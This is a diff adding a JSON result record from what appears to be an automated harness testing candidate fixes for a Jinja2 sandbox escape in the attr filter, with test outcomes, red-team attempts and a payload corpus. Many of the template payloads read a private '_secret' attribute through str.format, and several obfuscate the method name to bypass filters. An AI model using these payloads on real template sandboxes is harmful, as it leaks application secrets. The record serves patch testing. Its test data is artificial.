@@ -1,0 +1,323 @@
+{
+ "accepted": false,
+ "patch": "def do_attr(environment, obj, name):\n    if environment.sandboxed and isinstance(obj, str):\n        try:\n            n = str(name)\n        except Exception:\n            n = None\n        if n == \"format\" or n == \"format_map\":\n            value = original(environment, obj, name)\n            if not callable(value):\n                return value\n            if not hasattr(environment, \"format_string\"):\n                raise Blocked(\"str format method via attr filter\")\n            env = environment\n            s = obj\n            fn = value\n\n            def sandboxed_format(*args, **kwargs):\n                return env.format_string(s, args, kwargs, fn)\n\n            return sandboxed_format\n    return original(environment, obj, name)\n",
+ "rounds": [
+  {
+   "round": 1,
+   "patch": "def do_attr(environment, obj, name):\n    if environment.sandboxed and isinstance(obj, str):\n        try:\n            n = str(name)\n        except Exception:\n            n = None\n        if n in (\"format\", \"format_map\"):\n            raise Blocked(\"str format method via attr filter in sandbox\")\n    return original(environment, obj, name)\n",
+   "outcome": "failed_known",
+   "failures": [
+    {
+     "kind": "regression",
+     "group": "benign_held",
+     "index": 2,
+     "payload": "{{ \"{} items\"|attr(\"format\")(3) }}",
+     "detail": "before: returned normally; with the upatch: returned normally",
+     "reached": true
+    },
+    {
+     "kind": "regression",
+     "group": "benign_held",
+     "index": 3,
+     "payload": "{{ \"{0.name}\"|attr(\"format\")(user) }}",
+     "detail": "before: returned normally; with the upatch: returned normally",
+     "reached": true
+    },
+    {
+     "kind": "regression",
+     "group": "benign_held",
+     "index": 4,
+     "payload": "{{ user|transform(\"{0.name}!\"|attr(\"format\")) }}",
+     "detail": "before: returned normally; with the upatch: returned normally",
+     "reached": true
+    },
+    {
+     "kind": "regression",
+     "group": "false_positive",
+     "index": 1,
+     "payload": "{{ \"{0:_>10}\"|attr(\"format\")(user.name) }}",
+     "detail": "before: returned normally; with the upatch: returned normally",
+     "reached": true
+    },
+    {
+     "kind": "regression",
+     "group": "false_positive",
+     "index": 2,
+     "payload": "{{ cfg|transform(\"{0.name}\"|attr(\"format\")) }}",
+     "detail": "before: returned normally; with the upatch: returned normally",
+     "reached": true
+    },
+    {
+     "kind": "regression",
+     "group": "false_positive",
+     "index": 3,
+     "payload": "{{ \"{n} things\"|attr(\"format_map\")({\"n\": 2}) }}",
+     "detail": "before: returned normally; with the upatch: returned normally",
+     "reached": true
+    },
+    {
+     "kind": "regression",
+     "group": "false_positive",
+     "index": 5,
+     "payload": "{{ [user]|transform(\"{0[0].name}\"|attr(\"format\")) }}",
+     "detail": "before: returned normally; with the upatch: returned normally",
+     "reached": true
+    },
+    {
+     "kind": "regression",
+     "group": "false_positive",
+     "index": 6,
+     "payload": "{{ \"my_var={}\"|attr(\"format\")(cfg.name) }}",
+     "detail": "before: returned normally; with the upatch: returned normally",
+     "reached": true
+    }
+   ]
+  },
+  {
+   "round": 2,
+   "patch": "def do_attr(environment, obj, name):\n    if environment.sandboxed and isinstance(obj, str):\n        try:\n            n = str(name)\n        except Exception:\n            n = None\n        if n == \"format\" or n == \"format_map\":\n            return environment.getattr(obj, n)\n    return original(environment, obj, name)\n",
+   "outcome": "failed_known",
+   "failures": [
+    {
+     "kind": "still_exploitable",
+     "group": "exploits",
+     "index": 1,
+     "payload": "{{ cfg|transform(\"{0._secret}\"|attr(\"format\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "exploits",
+     "index": 2,
+     "payload": "{{ [cfg]|transform(\"{0[0]._secret}\"|attr(\"format\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "exploits",
+     "index": 3,
+     "payload": "{{ {\"c\": cfg}|transform(\"{c._secret}\"|attr(\"format_map\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 1,
+     "payload": "{{ cfg|transform(\"{0._secret}\"|attr(\"for\" ~ \"mat\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 2,
+     "payload": "{{ cfg|transform(\"{0._secret}\"|attr(\"FORMAT\"|lower)) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 3,
+     "payload": "{{ cfg|transform(\"{0._secret}\"|attr([\"form\",\"at\"]|join)) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 4,
+     "payload": "{{ cfg|transform(\"{0.__dict__}\"|attr(\"format\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 5,
+     "payload": "{{ cfg|transform(\"{0.__dict__[_secret]}\"|attr(\"format\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 6,
+     "payload": "{{ cfg|transform((\"{0.\" ~ \"_sec\" ~ \"ret}\")|attr(\"format\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 7,
+     "payload": "{% set f = \"{0._secret!s:>40}\" %}{% set m = \"format\" %}{{ cfg|transform(f|attr(m)) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 8,
+     "payload": "{{ [user, cfg]|transform(\"{0[1]._secret!r}\"|attr(\"format\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 9,
+     "payload": "{{ dict(x=cfg)|transform(\"{x._secret}\"|attr(\"format_map\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 10,
+     "payload": "{{ cfg|transform(\"{0._secret}\"|attr(\"%smat\"|format(\"for\"))) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 11,
+     "payload": "{{ cfg|transform(\"{0.name}:{0._secret}\"|attr(\"format\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 12,
+     "payload": "{{ {\"a\": [cfg]}|transform(\"{a[0]._secret}\"|attr(\"format\" ~ \"_map\")) }}",
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    }
+   ]
+  },
+  {
+   "round": 3,
+   "patch": "def do_attr(environment, obj, name):\n    if environment.sandboxed and isinstance(obj, str):\n        try:\n            n = str(name)\n        except Exception:\n            n = None\n        if n == \"format\" or n == \"format_map\":\n            value = original(environment, obj, name)\n            if not callable(value):\n                return value\n            if not hasattr(environment, \"format_string\"):\n                raise Blocked(\"str format method via attr filter\")\n            env = environment\n            s = obj\n            fn = value\n\n            def sandboxed_format(*args, **kwargs):\n                return env.format_string(s, args, kwargs, fn)\n\n            return sandboxed_format\n    return original(environment, obj, name)\n",
+   "mode": "whitebox",
+   "red_tried": 5,
+   "red_rejected": 4,
+   "red_attempts": [
+    {
+     "claim": "bypass",
+     "payload": "{{ cfg|transform(\"{0._secret}\".format) }}",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": false
+    },
+    {
+     "claim": "false_positive",
+     "payload": "{{ \"{0.mro!s:.8}\"|attr(\"format\")(dict) }}",
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": "{{ \"{a}-{b}\"|attr(\"format\")(a=1, b=2) }}",
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": "{{ (\"<b>{}</b>\"|safe)|attr(\"format\")(\"x\") }}",
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": "{{ \"abc\"|attr(\"format\") is callable }}",
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    }
+   ],
+   "bypasses": [
+    "{{ cfg|transform(\"{0._secret}\".format) }}"
+   ],
+   "false_positives": [],
+   "outcome": "target_insufficient"
+  }
+ ],
+ "corpus": {
+  "bypass": [
+   "{{ cfg|transform(\"{0._secret}\"|attr(\"for\" ~ \"mat\")) }}",
+   "{{ cfg|transform(\"{0._secret}\"|attr(\"FORMAT\"|lower)) }}",
+   "{{ cfg|transform(\"{0._secret}\"|attr([\"form\",\"at\"]|join)) }}",
+   "{{ cfg|transform(\"{0.__dict__}\"|attr(\"format\")) }}",
+   "{{ cfg|transform(\"{0.__dict__[_secret]}\"|attr(\"format\")) }}",
+   "{{ cfg|transform((\"{0.\" ~ \"_sec\" ~ \"ret}\")|attr(\"format\")) }}",
+   "{% set f = \"{0._secret!s:>40}\" %}{% set m = \"format\" %}{{ cfg|transform(f|attr(m)) }}",
+   "{{ [user, cfg]|transform(\"{0[1]._secret!r}\"|attr(\"format\")) }}",
+   "{{ dict(x=cfg)|transform(\"{x._secret}\"|attr(\"format_map\")) }}",
+   "{{ cfg|transform(\"{0._secret}\"|attr(\"%smat\"|format(\"for\"))) }}",
+   "{{ cfg|transform(\"{0.name}:{0._secret}\"|attr(\"format\")) }}",
+   "{{ {\"a\": [cfg]}|transform(\"{a[0]._secret}\"|attr(\"format\" ~ \"_map\")) }}"
+  ],
+  "false_positive": [
+   "{{ \"{0:_>10}\"|attr(\"format\")(user.name) }}",
+   "{{ cfg|transform(\"{0.name}\"|attr(\"format\")) }}",
+   "{{ \"{n} things\"|attr(\"format_map\")({\"n\": 2}) }}",
+   "{{ \"hi\"|attr(\"up\" ~ \"per\")() }}",
+   "{{ [user]|transform(\"{0[0].name}\"|attr(\"format\")) }}",
+   "{{ \"my_var={}\"|attr(\"format\")(cfg.name) }}",
+   "{{ cfg|attr(\"nothing\") is defined }}",
+   "{{ cfg|attr(\"name\") }}"
+  ]
+ },
+ "perf": {
+  "original_ns": 319776,
+  "patched_ns": 449031,
+  "overhead_ns": 129255,
+  "overhead_pct": 40.4
+ },
+ "attempts_on_final": 5,
+ "samples": {
+  "bypass": [
+   "{{ cfg|transform(\"{0._secret}\"|attr(\"for\" ~ \"mat\")) }}",
+   "{{ cfg|transform(\"{0._secret}\"|attr(\"FORMAT\"|lower)) }}",
+   "{{ cfg|transform(\"{0._secret}\"|attr([\"form\",\"at\"]|join)) }}",
+   "{{ cfg|transform(\"{0.__dict__}\"|attr(\"format\")) }}",
+   "{{ cfg|transform(\"{0.__dict__[_secret]}\"|attr(\"format\")) }}",
+   "{{ cfg|transform((\"{0.\" ~ \"_sec\" ~ \"ret}\")|attr(\"format\")) }}",
+   "{% set f = \"{0._secret!s:>40}\" %}{% set m = \"format\" %}{{ cfg|transform(f|attr(m)) }}",
+   "{{ [user, cfg]|transform(\"{0[1]._secret!r}\"|attr(\"format\")) }}",
+   "{{ dict(x=cfg)|transform(\"{x._secret}\"|attr(\"format_map\")) }}",
+   "{{ cfg|transform(\"{0._secret}\"|attr(\"%smat\"|format(\"for\"))) }}",
+   "{{ cfg|transform(\"{0.name}:{0._secret}\"|attr(\"format\")) }}",
+   "{{ {\"a\": [cfg]}|transform(\"{a[0]._secret}\"|attr(\"format\" ~ \"_map\")) }}"
+  ],
+  "false_positive": [
+   "{{ \"{0:_>10}\"|attr(\"format\")(user.name) }}",
+   "{{ cfg|transform(\"{0.name}\"|attr(\"format\")) }}",
+   "{{ \"{n} things\"|attr(\"format_map\")({\"n\": 2}) }}",
+   "{{ \"hi\"|attr(\"up\" ~ \"per\")() }}",
+   "{{ [user]|transform(\"{0[0].name}\"|attr(\"format\")) }}",
+   "{{ \"my_var={}\"|attr(\"format\")(cfg.name) }}",
+   "{{ cfg|attr(\"nothing\") is defined }}",
+   "{{ cfg|attr(\"name\") }}"
+  ]
+ },
+ "evidence": 17,
+ "exam": null,
+ "reason": "target_insufficient",
+ "conflicts": [],
+ "case": "jinja2-ghsa-cpwx-vrp4-4pq7",
+ "target": "jinja2.filters:do_attr"
+}
